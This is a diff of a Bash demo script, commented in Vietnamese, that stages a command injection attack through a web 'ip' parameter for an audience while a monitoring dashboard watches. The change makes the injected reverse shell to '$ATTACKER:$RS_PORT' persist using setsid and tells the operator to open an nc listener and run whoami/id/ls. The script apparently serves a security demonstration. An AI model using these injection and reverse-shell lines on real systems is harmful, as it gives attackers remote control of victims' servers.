@@ -130,10 +130,14 @@ echo
 
 # --- 5. (tùy chọn) reverse shell ra máy tấn công -----------------------------
 if [[ -n "$ATTACKER" ]]; then
-    say "5) Bắn reverse shell ra $ATTACKER:$RS_PORT (mở listener ở máy tấn công: nc -lvnp $RS_PORT)"
-    cmd "curl … 'ip=127.0.0.1;bash -i >& /dev/tcp/$ATTACKER/$RS_PORT 0>&1'"
-    inject "bash -c 'bash -i >& /dev/tcp/$ATTACKER/$RS_PORT 0>&1'"
+    say "5) Bắn reverse shell ra $ATTACKER:$RS_PORT"
+    warn "Ở MÁY TẤN CÔNG mở listener TƯƠNG TÁC trước (giữ foreground để gõ lệnh): nc -lvnp $RS_PORT"
+    cmd "curl … 'ip=127.0.0.1;setsid bash -c \"bash -i >& /dev/tcp/$ATTACKER/$RS_PORT 0>&1\" &'"
+    # setsid + & : tách khỏi tiến trình web nên shell SỐNG tiếp dù request HTTP đã kết thúc,
+    # để hội đồng gõ whoami/id/ls trên listener mà không bị rớt.
+    inject "setsid bash -c 'bash -i >& /dev/tcp/$ATTACKER/$RS_PORT 0>&1' &"
     eye "tab Diễn biến: giai đoạn 'Kết nối ra ngoài (điều khiển ngược)' tới $ATTACKER."
+    eye "shell giữ kết nối trên listener — gõ whoami/id/ls để chứng minh, Ctrl+C để đóng."
     echo
 fi
 
